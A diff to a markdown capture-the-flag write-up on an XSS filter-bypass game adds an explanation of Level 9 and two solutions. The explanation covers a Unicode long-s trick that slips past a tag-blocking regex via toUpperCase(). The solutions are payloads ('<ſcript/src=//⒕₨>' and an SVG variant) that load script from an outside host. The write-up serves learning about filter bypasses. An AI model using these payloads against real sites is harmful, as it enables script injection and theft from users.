@@ -348,6 +348,9 @@ This solution is **14 characters** length and is valid in Chrome and FF.
 
 ## [Level 9]
 
+Level 9 uses the following regular expression "<([a-zA-Z])" which prevents the user from adding any alphabet followed by an opening bracket (<) and hence preventing us from injecting a valid HTML tag. However the problem here is the toUpperCase() function does not handle unicode conversion very well. The ſ in unicode when passed through the toUpperCase() function would be converted to the letter "S" hence solving our problem.
+
+
 ### Code
 ```javascript
 function escape(input) {
@@ -362,6 +365,17 @@ function escape(input) {
 ```
 
 ### Solutions
+
+The following is a universal solution for all browsers:
+```
+<ſcript/src=//⒕₨></script>
+```
+
+We can have an even shorter version with svg in IE:
+
+```
+<svg><script/href=⒕₨ />
+```
 
 ### Background Info
 
